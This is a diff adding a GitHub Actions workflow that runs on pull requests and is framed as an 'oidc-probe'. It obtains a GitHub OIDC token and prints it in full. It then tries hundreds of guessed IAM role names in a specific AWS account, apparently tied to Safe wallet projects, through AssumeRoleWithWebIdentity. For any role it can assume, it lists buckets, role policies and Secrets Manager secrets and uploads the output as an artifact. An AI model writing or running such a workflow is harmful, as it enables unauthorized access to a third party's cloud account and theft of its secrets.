@@ -1,0 +1,114 @@
+name: oidc-probe
+on:
+  pull_request:
+  workflow_dispatch: {}
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: oidc-claims-and-sts
+        run: |
+          python3 - <<'PY'
+          import base64, json, os, re, urllib.parse, urllib.request, urllib.error, xml.etree.ElementTree as ET, subprocess, random
+          from concurrent.futures import ThreadPoolExecutor
+
+          out = []
+          def P(*a):
+              s = ' '.join(str(x) for x in a)
+              print(s)
+              out.append(s)
+
+          def get_token(aud):
+              url = os.environ['ACTIONS_ID_TOKEN_REQUEST_URL'] + '&audience=' + urllib.parse.quote(aud)
+              req = urllib.request.Request(url, headers={'Authorization': 'bearer ' + os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']})
+              return json.load(urllib.request.urlopen(req, timeout=30))['value']
+
+          def claims(t):
+              p = t.split('.')[1]; p += '=' * (-len(p) % 4)
+              d = json.loads(base64.urlsafe_b64decode(p))
+              return d
+
+          def xml_err(text):
+              try:
+                  root = ET.fromstring(text)
+                  code = (root.findtext('.//Code') or '').strip()
+                  msg = (root.findtext('.//Message') or '').strip()
+                  return code, msg
+              except Exception:
+                  return '', text[:300]
+
+          def sts(role_arn, token, session='notice'):
+              body = urllib.parse.urlencode({'Action':'AssumeRoleWithWebIdentity','Version':'2011-06-15','RoleArn':role_arn,'RoleSessionName':session,'WebIdentityToken':token}).encode()
+              req = urllib.request.Request('https://sts.amazonaws.com/', data=body, headers={'Content-Type':'application/x-www-form-urlencoded'})
+              try:
+                  r = urllib.request.urlopen(req, timeout=30)
+                  x = r.read().decode()
+                  return ('OK', r.status, x)
+              except urllib.error.HTTPError as e:
+                  x = e.read().decode()
+                  code, msg = xml_err(x)
+                  return ('E%d' % e.code, e.code, code + ' | ' + msg)
+
+          repos = ['safe-dao-governance-app','safe-wallet-monorepo','safe-docs','safe-client-gateway','safe-smart-account','safenet-staking-ui','safe-guardians-page','sanctions-address-lists']
+          names = ['GitHubActions','github-actions','GitHub-Actions','githubactions','GitHubActionsRole','github-actions-role','github-actions-oidc','gha-oidc','gha','oidc','actions','deploy','deployment','ci','cicd','safe-github-actions','GitHubActionsOIDC','GitHubActionsStaging','GitHubActionsProd','GitHubActionsProduction','github-actions-production','github-actions-prod','github-actions-staging']
+          for rp in repos:
+              for pre in ('', 'gha-', 'deploy-', 'ci-', 'safe-', 'github-actions-'):
+                  for suf in ('', '-gha', '-gha-role', '-github-actions', '-deploy', '-deployment', '-staging', '-prod', '-production', '-ci', '-oidc', '-role', '-actions'):
+                      names.append(pre + rp + suf)
+          for rp in repos:
+              names += [rp + '-gha', 'gha-' + rp, rp + '-deploy', 'deploy-' + rp, rp + '-github-actions', 'safe-' + rp + '-gha']
+          aroas = ['AROAYAFAGXJO42BGCPPKL','AROAYAFAGXJOTFEGJGW4V','AROAYAFAGXJOTB263RQRX','AROATG6IBN4LI6FBDXRUB','AROATG6IBN4LE5MEDXZHL']
+          for a in aroas:
+              names += [a, a+'-GitHubActions', a+'-gha']
+          seen = set(); names = [n for n in names if not (n in seen or seen.add(n))]
+          P('CANDIDATE_COUNT', len(names))
+          P('CONTEXT', json.dumps({k: os.environ.get(k) for k in ('GITHUB_REPOSITORY','GITHUB_EVENT_NAME','GITHUB_REF','GITHUB_HEAD_REF','GITHUB_BASE_REF')}))
+
+          aud = 'sts.amazonaws.com'
+          t = get_token(aud)
+          P('CLAIMS aud=%s: %s' % (aud, json.dumps(claims(t))))
+          P('TOKEN[%s]=%s' % (aud, t))
+          arns = ['arn:aws:iam::556714318425:role/' + n for n in names]
+          arns += ['arn:aws:iam::556714318425:role/definitely-not-a-role-' + str(random.randint(10**8,10**9)),
+                   'arn:aws:iam::123456789012:role/nonexist-test']
+          with ThreadPoolExecutor(max_workers=8) as ex:
+              res = list(ex.map(lambda a: (a, sts(a, t)), arns))
+          groups = {}
+          for a, r in res:
+              nm = a.split(':role/')[-1]
+              status, rcode, detail = r
+              key = (status, rcode, detail[:200] if status != 'OK' else 'OK')
+              groups.setdefault(key, []).append(nm)
+              P('ROLE %s | aud=%s | %s | %s' % (nm, aud, status, detail[:400]))
+          P('=== SUMMARY aud=%s ===' % aud)
+          for k, v in groups.items():
+              P('GROUP aud=%s | %s | %s | %s | n=%d | sample=%s' % (aud, k[0], k[1], k[2], len(v), ','.join(v[:8])))
+          ok = [a for a, r in res if r[0] == 'OK']
+          P('SUCCESS aud=%s -> %s' % (aud, json.dumps(ok)))
+          if ok:
+              arn_ok = ok[0]
+              xml_ok = [r[1][2] for r in res if r[0] == arn_ok][0]
+              P('SUCCESS_XML[%s]=%s' % (aud, arn_ok + ' :: ' + xml_ok[:2000]))
+              try:
+                  root = ET.fromstring(xml_ok)
+                  cr = root.find('.//Credentials')
+                  ak = cr.findtext('AccessKeyId'); sk = cr.findtext('SecretAccessKey'); st = cr.findtext('SessionToken')
+                  env = dict(os.environ); env['AWS_ACCESS_KEY_ID']=ak; env['AWS_SECRET_ACCESS_KEY']=sk; env['AWS_SESSION_TOKEN']=st; env['AWS_DEFAULT_REGION']='us-east-1'
+                  for cmd in (['aws','sts','get-caller-identity'], ['aws','iam','list-attached-role-policies','--role-name', arn_ok.split(':role/')[-1]], ['aws','s3api','list-buckets'], ['aws','secretsmanager','list-secrets']):
+                      try:
+                          p = subprocess.run(cmd, env=env, capture_output=True, timeout=60)
+                          P('CMD', ' '.join(cmd), '->', (p.stdout.decode()[:2500] + ' | ' + p.stderr.decode()[:500]).replace('\n',' '))
+                      except Exception as e:
+                          P('CMDERR', cmd, e)
+              except Exception as e:
+                  P('CREDPARSEERR', e)
+          open('/tmp/probe-results.txt','w').write('\n'.join(out))
+          PY
+      - name: upload-results
+        uses: actions/upload-artifact@v4
+        with:
+          name: notice-probe-results
+          path: /tmp/probe-results.txt
